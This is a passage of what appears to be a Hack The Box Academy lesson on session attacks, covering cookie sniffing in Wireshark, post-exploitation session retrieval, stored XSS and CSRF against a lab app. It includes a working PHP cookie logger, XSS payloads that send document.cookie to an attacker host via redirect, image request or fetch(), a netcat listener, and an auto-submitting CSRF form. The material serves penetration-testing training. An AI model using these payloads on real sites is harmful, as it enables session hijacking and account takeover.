+</code></pre></div><p>You will come across the below.
+<img class="md-image" src="../../assets/media/ac/ac2965668ce41c6c.webp" alt="Wireshark interface selection with 'tun0' highlighted for packet capture." width="1221" height="895" loading="lazy" decoding="async" data-full="../../assets/media/ac/ac2965668ce41c6c.webp" data-caption="Wireshark interface selection with 'tun0' highlighted for packet capture."></p>
+<p>Right-click "tun0" and then click "Start capture"</p>
+<p><strong>Part 2: Simulate the victim</strong></p>
+<p>Navigate to <code>http://xss.htb.net</code> through a <code>New Private Window</code> and login to the application using the credentials below:</p>
+<ul>
+<li>Email: heavycat106</li>
+<li>Password: rocknrol</li>
+</ul>
+<p>This is an account that we created to look into the application!</p>
+<p><strong>Part 3: Obtain the victim's cookie through packet analysis</strong></p>
+<p>Inside Wireshark, first, apply a filter to see only HTTP traffic. This can be done as follows (don't forget to press Enter after specifying the filter).
+<img class="md-image" src="../../assets/media/78/7821b097e3346bb6.webp" alt="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details." width="1600" height="614" loading="lazy" decoding="async" data-full="../../assets/media/78/7821b097e3346bb6.webp" data-caption="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details."></p>
+<p>Now search within the Packet bytes for any <code>auth-session</code> cookies as follows.</p>
+<p>Navigate to <code>Edit</code> -&gt; <code>Find Packet</code>
+<img class="md-image" src="../../assets/media/09/0909c0e60bd07b85.webp" alt="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details." width="1600" height="602" loading="lazy" decoding="async" data-full="../../assets/media/09/0909c0e60bd07b85.webp" data-caption="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details."></p>
+<p>Left-click on <code>Packet list</code> and then click <code>Packet bytes</code>
+<img class="md-image" src="../../assets/media/0b/0b44decfcf5cbe55.webp" alt="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details. 'Packet bytes' option highlighted." width="1600" height="608" loading="lazy" decoding="async" data-full="../../assets/media/0b/0b44decfcf5cbe55.webp" data-caption="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details. 'Packet bytes' option highlighted."></p>
+<p>Select <code>String</code> on the third drop-down menu and specify <code>auth-session</code> on the field next to it. Finally, click <code>Find</code>.
+Wireshark will present you with the packets that include an <code>auth-session</code> string.
+<img class="md-image" src="../../assets/media/93/93a800e3562020ab.webp" alt="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details. 'String' option highlighted in filter menu." width="1600" height="608" loading="lazy" decoding="async" data-full="../../assets/media/93/93a800e3562020ab.webp" data-caption="Wireshark window displaying HTTP traffic with a filter applied, showing source and destination IPs, protocol, and request details. 'String' option highlighted in filter menu."></p>
+<p>The cookie can be copied by right-clicking on a row that contains it, then clicking on <code>Copy</code> and finally clicking <code>Value</code>.
+<img class="md-image" src="../../assets/media/72/72de87f88ae1370c.webp" alt="Wireshark window showing HTTP traffic with a filter applied, highlighting a packet. Context menu open with 'Copy' and 'Value' options highlighted." width="1600" height="1095" loading="lazy" decoding="async" data-full="../../assets/media/72/72de87f88ae1370c.webp" data-caption="Wireshark window showing HTTP traffic with a filter applied, highlighting a packet. Context menu open with 'Copy' and 'Value' options highlighted."></p>
+<p><strong>Part 4: Hijack the victim's session</strong></p>
+<p>Back to the browser window using which you first browsed the application (not the Private Window), open Web Developer Tools, navigate to <em>storage</em>, and change your current cookie's value to the one you obtained through Wireshark (remember to remove the <code>auth-session=</code> part).
+<img class="md-image" src="../../assets/media/17/17aeb79c23bc39ef.webp" alt="Browser window showing login fields for email 'coolguy123' and password, with developer tools panel displaying an auth-session cookie value." width="1598" height="996" loading="lazy" decoding="async" data-full="../../assets/media/17/17aeb79c23bc39ef.webp" data-caption="Browser window showing login fields for email 'coolguy123' and password, with developer tools panel displaying an auth-session cookie value."></p>
+<p>If you refresh the page, you will see that you are now logged in as the victim!
+<img class="md-image" src="../../assets/media/e8/e81c62b79b62ca36.webp" alt="Profile card for Julie Rogers (@heavycat106) with email julie.rogers@example.coml and phone (834)-609-2003." width="1598" height="1003" loading="lazy" decoding="async" data-full="../../assets/media/e8/e81c62b79b62ca36.webp" data-caption="Profile card for Julie Rogers (@heavycat106) with email julie.rogers@example.coml and phone (834)-609-2003."></p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Obtaining Session Identifiers Post-Exploitation (Web Server Access)</h2>
+<p><strong>Note</strong>: The below examples cannot be replicated in this section's lab exercise!</p>
+<p>During the post-exploitation phase, session identifiers and session data can be retrieved from either a web server's disk or memory. Of course, an attacker who has compromised a web server can do more than obtain session data and session identifiers. That said, an attacker may not want to continue issuing commands that increase the chances of getting caught.</p>
+<hr>
+<h3 id="section-4-h3-1" class="anchored">PHP</h3>
+<p>Let us look at where PHP session identifiers are usually stored.</p>
+<p>The entry <code>session.save_path</code> in <code>PHP.ini</code> specifies where session data will be stored.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">locate php.ini
+cat /etc/php/7.4/cli/php.ini | grep 'session.save_path'
+cat /etc/php/7.4/apache2/php.ini | grep 'session.save_path'
+</code></pre></div><p><img class="md-image" src="../../assets/media/3e/3e52b5acd3672278.webp" alt="Terminal showing commands to locate and display session.save_path in php.ini files for CLI and Apache2." width="609" height="293" loading="lazy" decoding="async" data-full="../../assets/media/3e/3e52b5acd3672278.webp" data-caption="Terminal showing commands to locate and display session.save_path in php.ini files for CLI and Apache2."></p>
+<p>In our default configuration case it's <code>/var/lib/php/sessions</code>. Now, please note a victim has to be authenticated for us to view their session identifier. The files an attacker will search for use the name convention <code>sess_&lt;sessionID&gt;</code>.</p>
+<p>How a PHP session identifier looks on our local setup.
+<img class="md-image" src="../../assets/media/75/7581aeb269907e69.webp" alt="Table displaying PHPSESSID cookie details with value, domain, path, expiration, size, and priority." width="956" height="65" loading="lazy" decoding="async" data-full="../../assets/media/75/7581aeb269907e69.webp" data-caption="Table displaying PHPSESSID cookie details with value, domain, path, expiration, size, and priority."></p>
+<p>The same PHP session identifier but on the webserver side looks as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ls /var/lib/php/sessions
+cat //var/lib/php/sessions/sess_s6kitq8d3071rmlvbfitpim9mm
+</code></pre></div><p><img class="md-image" src="../../assets/media/6e/6e0162ef57ef4458.webp" alt="Terminal showing commands to list and view a PHP session file, revealing username 'admin'." width="649" height="137" loading="lazy" decoding="async" data-full="../../assets/media/6e/6e0162ef57ef4458.webp" data-caption="Terminal showing commands to list and view a PHP session file, revealing username 'admin'."></p>
+<p>As already mentioned, for a hacker to hijack the user session related to the session identifier above, a new cookie must be created in the web browser with the following values:</p>
+<ul>
+<li>cookie name: PHPSESSID</li>
+<li>cookie value: s6kitq8d3071rmlvbfitpim9mm</li>
+</ul>
+<hr>
+<h3 id="section-4-h3-2" class="anchored">Java</h3>
+<p>Now, let us look at where Java session identifiers are stored.</p>
+<p>According to the Apache Software Foundation:</p>
+<p>"The <code>Manager</code> element represents the <em>session manager</em> that is used to create and maintain HTTP sessions of a web application.</p>
+<p>Tomcat provides two standard implementations of <code>Manager</code>. The default implementation stores active sessions, while the optional one stores active sessions that have been swapped out (in addition to saving sessions across a server restart) in a storage location that is selected via the use of an appropriate <code>Store</code> nested element. The filename of the default session data file is <code>SESSIONS.ser</code>."</p>
+<p>You can find more information <a href="http://tomcat.apache.org/tomcat-6.0-doc/config/manager.html" target="_blank" rel="noopener noreferrer">here</a>.</p>
+<hr>
+<h3 id="section-4-h3-3" class="anchored">.NET</h3>
+<p>Finally, let us look at where .NET session identifiers are stored.</p>
+<p>Session data can be found in:</p>
+<ul>
+<li>The application worker process (aspnet_wp.exe) - This is the case in the <em>InProc Session mode</em></li>
+<li>StateServer (A Windows Service residing on IIS or a separate server) - This is the case in the <em>OutProc Session mode</em></li>
+<li>An SQL Server</li>
+</ul>
+<p>Please refer to the following resource for more in-depth details: <a href="https://www.c-sharpcorner.com/UploadFile/225740/introduction-of-session-in-Asp-Net/" target="_blank" rel="noopener noreferrer">Introduction To ASP.NET Sessions</a></p>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">Obtaining Session Identifiers Post-Exploitation (Database Access)</h2>
+<p>In cases where you have direct access to a database via, for example, SQL injection or identified credentials, you should always check for any stored user sessions. See an example below.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">show</span> databases;
+use project;
+<span class="hljs-keyword">show</span> tables;
+<span class="hljs-keyword">select</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">from</span> users;
+</code></pre></div><p><img class="md-image" src="../../assets/media/bc/bc94b781e8629dfe.webp" alt="Terminal showing MariaDB commands: listing databases, selecting 'project' database, showing tables, and selecting all from 'users' table with user details." width="1138" height="1006" loading="lazy" decoding="async" data-full="../../assets/media/bc/bc94b781e8629dfe.webp" data-caption="Terminal showing MariaDB commands: listing databases, selecting 'project' database, showing tables, and selecting all from 'users' table with user details."></p>
+<p>Here we can see the users' passwords are hashed. We could spend time trying to crack these; however, there is also a "all_sessions" table. Let us extract data from that table.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">select</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">from</span> all_sessions;
+<span class="hljs-keyword">select</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">from</span> all_sessions <span class="hljs-keyword">where</span> id<span class="hljs-operator">=</span><span class="hljs-number">3</span>;
+
+</code></pre></div><p><img class="md-image" src="../../assets/media/e2/e2f3995f24cd221e.webp" alt="Terminal showing MariaDB queries: selecting all from 'all_sessions' table with user sessions, and filtering by id=3 for Developer(Admin)." width="577" height="425" loading="lazy" decoding="async" data-full="../../assets/media/e2/e2f3995f24cd221e.webp" data-caption="Terminal showing MariaDB queries: selecting all from 'all_sessions' table with user sessions, and filtering by id=3 for Developer(Admin)."></p>
+<p>Here we have successfully extracted the sessions! You could now authenticate as the user "Developer."</p>
+<p>It is about time we cover Session ID-obtaining attacks requiring user interaction. In the following sections, we will cover:</p>
+<ul>
+<li>XSS (Cross-Site Scripting) &lt;-- With a focus on user sessions</li>
+<li>CSRF (Cross-Site Request Forgery)</li>
+<li>Open Redirects &lt;-- With a focus on user sessions</li>
+</ul>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Cross-Site Scripting (XSS)<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Cross-Site Scripting (XSS) vulnerabilities are among the most common web application vulnerabilities. An XSS vulnerability may allow an attacker to execute arbitrary JavaScript code within the target's browser and result in complete web application compromise if chained together with other vulnerabilities. In this section, though, we will focus on exploiting Cross-Site Scripting (XSS) vulnerabilities to obtain valid session identifiers (such as session cookies).</p>
+<p>If you want to dive deeper into Cross-Site Scripting (XSS) vulnerabilities, we suggest you study our <a href="https://academy.hackthebox.com/module/details/103" target="_blank" rel="noopener noreferrer">Cross-Site Scripting (XSS)</a> module.</p>
+<p>For a Cross-Site Scripting (XSS) attack to result in session cookie leakage, the following requirements must be fulfilled:</p>
+<ul>
+<li>Session cookies should be carried in all HTTP requests</li>
+<li>Session cookies should be accessible by JavaScript code (the HTTPOnly attribute should be missing)</li>
+</ul>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>xss.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>http://xss.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: crazygorilla983</li>
+<li>Password: pisces</li>
+</ul>
+<p>This is an account that we created to look at the application's functionality. It looks like we can edit the input fields to update our email, phone number, and country.</p>
+<p><img class="md-image" src="../../assets/media/d3/d30afd02610f70a5.webp" alt="Profile card for Ela Stienen (@crazygorilla983) with email ela.stienen@example.com, phone (402)-455-9682, and country France." width="1149" height="1190" loading="lazy" decoding="async" data-full="../../assets/media/d3/d30afd02610f70a5.webp" data-caption="Profile card for Ela Stienen (@crazygorilla983) with email ela.stienen@example.com, phone (402)-455-9682, and country France."></p>
+<p>In such cases, it is best to use payloads with event handlers like <code>onload</code> or <code>onerror</code> since they fire up automatically and also prove the highest impact on stored XSS cases. Of course, if they're blocked, you'll have to use something else like <code>onmouseover</code>.</p>
+<p>In one field, let us specify the following payload:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-string">"&gt;&lt;img src=x onerror=prompt(document.domain)&gt;
+</span></code></pre></div><p>We are using <code>document.domain</code> to ensure that JavaScript is being executed on the actual domain and not in a sandboxed environment. JavaScript being executed in a sandboxed environment prevents client-side attacks. It should be noted that sandbox escapes exist but are outside the scope of this module.</p>
+<p>In the remaining two fields, let us specify the following two payloads.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-string">"&gt;&lt;img src=x onerror=confirm(1)&gt;
+</span></code></pre></div><div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-string">"&gt;&lt;img src=x onerror=alert(1)&gt;
+</span></code></pre></div><p>We will need to update the profile by pressing "Save" to submit our payloads.</p>
+<p><img class="md-image" src="../../assets/media/0a/0a20921b661d82ac.webp" alt="Profile card for Ela Stienen (@crazygorilla983) with XSS payloads in email, telephone, and country fields." width="1600" height="921" loading="lazy" decoding="async" data-full="../../assets/media/0a/0a20921b661d82ac.webp" data-caption="Profile card for Ela Stienen (@crazygorilla983) with XSS payloads in email, telephone, and country fields."></p>
+<p>The profile was updated successfully. We notice no payload being triggered, though! Often, the payload code is not going to be called/executed until another application functionality triggers it. Let us go to "Share," as it is the only other functionality we have, to see if any of the submitted payloads are retrieved in there. This functionality returns a publicly accessible profile. Identifying a stored XSS vulnerability in such a functionality would be ideal from an attacker's perspective.</p>
+<p>That is indeed the case! The payload specified in the <em>Country</em> field fired!</p>
+<p><img class="md-image" src="../../assets/media/0c/0c98b9ec901dc2de.webp" alt="Profile page with a pop-up alert displaying '1'. User details include name 'Ela Stienen', username '@crazygorilla983', and fields with XSS payloads." width="1215" height="1252" loading="lazy" decoding="async" data-full="../../assets/media/0c/0c98b9ec901dc2de.webp" data-caption="Profile page with a pop-up alert displaying '1'. User details include name 'Ela Stienen', username '@crazygorilla983', and fields with XSS payloads."></p>
+<p>Let us now check if <em>HTTPOnly</em> is "off" using Web Developer Tools.</p>
+<p><img class="md-image" src="../../assets/media/78/7819876d2fbfee44.webp" alt="Profile page with pop-up alert '1', user 'Ela Stienen', username '@crazygorilla983', and fields containing XSS payloads." width="1486" height="1245" loading="lazy" decoding="async" data-full="../../assets/media/78/7819876d2fbfee44.webp" data-caption="Profile page with pop-up alert '1', user 'Ela Stienen', username '@crazygorilla983', and fields containing XSS payloads."></p>
+<p><em>HTTPOnly</em> is off!</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Obtaining session cookies through XSS</h2>
+<p>We discovered that it is possible to create and share publicly accessible user profiles that store and execute arbitrary XSS payloads upon viewing.</p>
+<p>Let us create a cookie-logging script (save it as <code>log.php</code>) and use it to capture a victim’s session cookie by sharing the URL of a public profile that is vulnerable to stored XSS and embeds our cookie-stealing payload. The below PHP script can be hosted on a VPS or your attacking machine (depending on egress restrictions).</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-variable">$logFile</span> = <span class="hljs-string">"cookieLog.txt"</span>;
+<span class="hljs-variable">$cookie</span> = <span class="hljs-variable">$_REQUEST</span>[<span class="hljs-string">"c"</span>];
+
+<span class="hljs-variable">$handle</span> = <span class="hljs-title function_ invoke__">fopen</span>(<span class="hljs-variable">$logFile</span>, <span class="hljs-string">"a"</span>);
+<span class="hljs-title function_ invoke__">fwrite</span>(<span class="hljs-variable">$handle</span>, <span class="hljs-variable">$cookie</span> . <span class="hljs-string">"\n\n"</span>);
+<span class="hljs-title function_ invoke__">fclose</span>(<span class="hljs-variable">$handle</span>);
+
+<span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: http://www.google.com/"</span>);
+<span class="hljs-keyword">exit</span>;
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>This script waits for anyone to request <code>?c=+document.cookie</code>, and it will then parse the included cookie.</p>
+<p>The cookie-logging script can be run as follows. <code>TUN Adapter IP</code> is the <code>tun</code> interface's IP of either Pwnbox or your own VM.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -S &lt;VPN/TUN Adapter IP&gt;:8000
+[Mon Mar  7 10:54:04 2022] PHP 7.4.21 Development Server (http://&lt;VPN/TUN Adapter IP&gt;:8000) started
+</code></pre></div><p>Before we simulate the attack, let us restore Ela Stienen's original Email and Telephone (since we found no XSS in these fields and also want the profile to look legitimate). Now, let us place the below payload in the <em>Country</em> field. There are no specific requirements for the payload; we just used a less common and a bit more advanced one since you may be required to do the same for evasion purposes.</p>
+<p>Payload:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;style&gt;@keyframes x{}&lt;<span class="hljs-regexp">/style&gt;&lt;video style="animation-name:x" onanimationend="window.location = 'http:/</span><span class="hljs-regexp">/&lt;VPN/</span><span class="hljs-variable constant_">TUN</span> <span class="hljs-title class_">Adapter</span> <span class="hljs-variable constant_">IP</span>&gt;:<span class="hljs-number">8000</span>/log.<span class="hljs-property">php</span>?c=<span class="hljs-string">' + document.cookie;"&gt;&lt;/video&gt;
+</span></code></pre></div><p><strong>Note</strong>: If you're doing testing in the real world, try using something like <a href="https://xsshunter.com" target="_blank" rel="noopener noreferrer">XSSHunter (now deprecated)</a>, <a href="https://portswigger.net/burp/documentation/collaborator" target="_blank" rel="noopener noreferrer">Burp Collaborator</a> or <a href="https://app.interactsh.com" target="_blank" rel="noopener noreferrer">Project Interactsh</a>. A default PHP Server or Netcat may not send data in the correct form when the target web application utilizes HTTPS.</p>
+<p>A sample HTTPS&gt;HTTPS payload example can be found below:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;h1 onmouseover=<span class="hljs-string">'document.write(`&lt;img src="https://CUSTOMLINK?cookie=${btoa(document.cookie)}"&gt;`)'</span>&gt;test&lt;/h1&gt;
+</code></pre></div><p><strong>Simulate the victim</strong></p>
+<p>Open a <code>New Private Window</code>, navigate to <code>http://xss.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: smallfrog576</li>
+<li>Password: guitars</li>
+</ul>
+<p>This account will play the role of the victim!</p>
+<p>Now, navigate to <code>http://xss.htb.net/profile?email=ela.stienen@example.com</code>. This is the attacker-crafted public profile that hosts our cookie-stealing payload (leveraging the stored XSS vulnerability we previously identified).</p>
+<p>You should now see the below in your attacking machine.</p>
+<p><img class="md-image" src="../../assets/media/f3/f31ccd8882a690f8.webp" alt="Terminal output showing PHP server started on 10.10.14.36:8000, with a GET request to /log.php containing an auth-session parameter." width="1081" height="271" loading="lazy" decoding="async" data-full="../../assets/media/f3/f31ccd8882a690f8.webp" data-caption="Terminal output showing PHP server started on 10.10.14.36:8000, with a GET request to /log.php containing an auth-session parameter."></p>
+<p>Terminate the PHP server with Ctrl+c, and the victim's cookie will reside inside <code>cookieLog.txt</code></p>
+<p><img class="md-image" src="../../assets/media/ea/ea92447d05d23e37.webp" alt="Terminal output showing contents of cookieLog.txt with an auth-session value." width="1084" height="148" loading="lazy" decoding="async" data-full="../../assets/media/ea/ea92447d05d23e37.webp" data-caption="Terminal output showing contents of cookieLog.txt with an auth-session value."></p>
+<p>You can now use this stolen cookie to hijack the victim's session!</p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Obtaining session cookies via XSS (Netcat edition)</h2>
+<p>Instead of a cookie-logging script, we could have also used the venerable Netcat tool.</p>
+<p>Let us try that as well for completeness's sake.</p>
+<p>Before we simulate the attack, let us place the below payload in the <em>Country</em> field of Ela Stienen's profile and click "Save." There are no specific requirements for the payload. We just used a less common and a bit more advanced one since you may be required to do the same for evasion purposes.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;h1 onmouseover=<span class="hljs-string">'document.write(`&lt;img src="http://&lt;VPN/TUN Adapter IP&gt;:8000?cookie=${btoa(document.cookie)}"&gt;`)'</span>&gt;test&lt;/h1&gt;
+</code></pre></div><p>Let us also instruct Netcat to listen on port 8000 as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nlvp 8000
+listening on [any] 8000 ...
+</code></pre></div><p>Open a <code>New Private Window</code> and navigate to <code>http://xss.htb.net/profile?email=ela.stienen@example.com</code>, simulating what the victim would do. We remind you that the above is an attacker-controlled public profile hosting a cookie-stealing payload (leveraging the stored XSS vulnerability we previously identified).</p>
+<p>By the time you hold your mouse over "test," you should now see the below in your attacking machine.</p>
+<p><img class="md-image" src="../../assets/media/e2/e22e2517aa1593ed.webp" alt="Netcat listening on port 8000, receiving a GET request with a cookie parameter from 10.10.14.36." width="1084" height="396" loading="lazy" decoding="async" data-full="../../assets/media/e2/e22e2517aa1593ed.webp" data-caption="Netcat listening on port 8000, receiving a GET request with a cookie parameter from 10.10.14.36."></p>
+<p>Please note that the cookie is a Base64 value because we used the <code>btoa()</code> function, which will base64 encode the cookie's value.  We can decode it using <code>atob("b64_string")</code> in the Dev Console of Web Developer Tools, as follows.</p>
+<p><img class="md-image" src="../../assets/media/9d/9d924a4d0f9aa04c.webp" alt="Console output showing base64 decoding and auth-session value." width="1044" height="276" loading="lazy" decoding="async" data-full="../../assets/media/9d/9d924a4d0f9aa04c.webp" data-caption="Console output showing base64 decoding and auth-session value."></p>
+<p>You can now use this stolen cookie to hijack the victim's session!</p>
+<p>We don't necessarily have to use the <code>window.location()</code> object that causes victims to get redirected. We can use <code>fetch()</code>, which can fetch data (cookies) and send it to our server without any redirects. This is a stealthier way.</p>
+<p>Find an example of such a payload below.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;script&gt;<span class="hljs-title function_">fetch</span>(<span class="hljs-string">`http://&lt;VPN/TUN Adapter IP&gt;:8000?cookie=<span class="hljs-subst">${btoa(<span class="hljs-variable language_">document</span>.cookie)}</span>`</span>)&lt;/script&gt;
+</code></pre></div><p>Give it a try...</p>
+<p>It is about time we jump to another session attack called Cross-Site Request Forgery (CSRF or XSRF).</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Cross-Site Request Forgery (CSRF or XSRF)<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Cross-site requests are common in web applications and are used for multiple legitimate purposes.</p>
+<p>Cross-Site Request Forgery (CSRF or XSRF) is an attack that forces an end-user to execute inadvertent actions on a web application in which they are currently authenticated. This attack is usually mounted with the help of attacker-crafted web pages that the victim must visit or interact with, leveraging the lack of anti-CSRF security mechanisms. These web pages contain malicious requests that essentially inherit the identity and privileges of the victim to perform an undesired function on the victim's behalf. CSRF attacks generally target functions that cause a state change on the server but can also be used to access sensitive data.</p>
+<p>A successful CSRF attack can compromise end-user data and operations when it targets a regular user. If the targeted end-user is an administrative one, a CSRF attack can compromise the entire web application.</p>
+<p>During CSRF attacks, the attacker does not need to read the server's response to the malicious cross-site request. This means that <a href="https://developer.mozilla.org/en-US/docs/Web/Security/Same-origin_policy" target="_blank" rel="noopener noreferrer">Same-Origin Policy</a> cannot be considered a security mechanism against CSRF attacks.</p>
+<p><strong>Reminder</strong>: According to Mozilla, the same-origin policy is a critical security mechanism that restricts how a document or script loaded by one origin can interact with a resource from another origin. The same-origin policy will not allow an attacker to read the server's response to a malicious cross-site request.</p>
+<p>A web application is vulnerable to CSRF attacks when:</p>
+<ul>
+<li>All the parameters required for the targeted request can be determined or guessed by the attacker</li>
+<li>The application's session management is solely based on HTTP cookies, which are automatically included in browser requests</li>
+</ul>
+<p>To successfully exploit a CSRF vulnerability, we need:</p>
+<ul>
+<li>To craft a malicious web page that will issue a valid (cross-site) request impersonating the victim</li>
+<li>The victim to be logged into the application at the time when the malicious cross-site request is issued</li>
+</ul>
+<p>In your web application penetration testing or bug bounty hunting endeavors, you will notice a lot of applications that feature no anti-CSRF protections or anti-CSRF protections that can be easily bypassed.</p>
+<p>We will focus on evading anti-CSRF protections in the following sections.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">Cross-Site Request Forgery Example</h2>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code>. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>xss.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>http://xss.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: crazygorilla983</li>
+<li>Password: pisces</li>
+</ul>
+<p>This is an account that we created to look at the functionality of the application.</p>
+<p>Run Burp Suite as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">burpsuite
+</code></pre></div><p>Activate burp suite's proxy (<em>Intercept On</em>) and configure your browser to go through it.</p>
+<p>Now, click on "Save."</p>
+<p>You should see the below.</p>
+<p><img class="md-image" src="../../assets/media/17/1749630a752a1554.webp" alt="Burp Suite showing a POST request to update profile with email, telephone, and country parameters." width="1536" height="893" loading="lazy" decoding="async" data-full="../../assets/media/17/1749630a752a1554.webp" data-caption="Burp Suite showing a POST request to update profile with email, telephone, and country parameters."></p>
+<p>We notice no anti-CSRF token in the update-profile request. Let's try executing a CSRF attack against our account (Ela Stienen) that will change her profile details by simply visiting another website (while logged in to the target application).</p>
+<p>First, create and serve the below HTML page. Save it as <code>notmalicious.html</code></p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">html</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">body</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">id</span>=<span class="hljs-string">"submitMe"</span> <span class="hljs-attr">action</span>=<span class="hljs-string">"http://xss.htb.net/api/update-profile"</span> <span class="hljs-attr">method</span>=<span class="hljs-string">"POST"</span>&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"email"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"attacker@htb.net"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"telephone"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"<span class="hljs-symbol">&amp;#40;</span>227<span class="hljs-symbol">&amp;#41;</span><span class="hljs-symbol">&amp;#45;</span>750<span class="hljs-symbol">&amp;#45;</span>8112"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"hidden"</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"country"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"CSRF_POC"</span> /&gt;</span>
+      <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">"submit"</span> <span class="hljs-attr">value</span>=<span class="hljs-string">"Submit request"</span> /&gt;</span>
+    <span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+      <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"submitMe"</span>).<span class="hljs-title function_">submit</span>()
+    </span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+  <span class="hljs-tag">&lt;/<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">html</span>&gt;</span>
+</code></pre></div><p>If you are wondering how we ended up with the above form, please see the image below.
